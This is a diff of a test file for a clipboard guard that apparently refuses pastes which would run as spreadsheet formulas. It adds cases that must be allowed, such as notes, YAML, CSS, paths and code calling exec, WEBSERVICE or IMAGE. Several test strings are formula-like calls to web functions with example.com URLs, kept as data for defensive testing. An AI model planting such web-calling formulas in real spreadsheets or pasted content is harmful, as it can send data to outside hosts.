       let said = "taken";
       try {
         refuseOnClipboard(text);
@@ -816,6 +1157,10 @@ describe("windows no agent may read or work, and consoles", () => {
       expect(said).not.toContain("example.com");
     }
     for (const text of ["=SUM(A1:A3)", "hello", "", "a web service, called from the shop"]) expect(() => refuseOnClipboard(text)).not.toThrow();
+    // A paste does not autocomplete, and a sign followed by a space and prose is no formula (17/1.3):
+    // notes, YAML, CSS, a diff and a list of paths go on the clipboard.
+    const notes = ["- See https://docs.example.com for details", "depends_on:\n  - web\n- web", '@import url("https://fonts.googleapis.com/css2?family=Inter");', "- C:\\Users\\me\\project", "C:\\Tools;C:\\Windows\\System32;D:\\bin", "+ const url = 'https://example.com';", "- Ask Copilot\n- Fix the image\n- remove the filter\n    - py", "=W", "a\r\n=sum(A1)+web", "  @IMAGE(\"https://example.com/a.png\")"];
+    for (const text of notes) expect([text, (() => { try { refuseOnClipboard(text); return "taken"; } catch (err) { return (err as Error).message; } })()]).toEqual([text, "taken"]);
     // Code that only calls a function of such a name is no formula when pasted (16/1.3).
     const code = ["transform: translate(-50%, -50%);", "exec(open('setup.py').read())", "EXEC(@sql)", "CALL(proc_name)", 'img = image("a.png")', "rtd(x)", "x = -call(y)", "const picture = new Image(200, 100);", "  webservice(url)\n  translate(x)", 'WEBSERVICE("https://example.com/")'];
     // A line that starts with a sign is a formula, though: "-- py(x)" is =--PY(x).
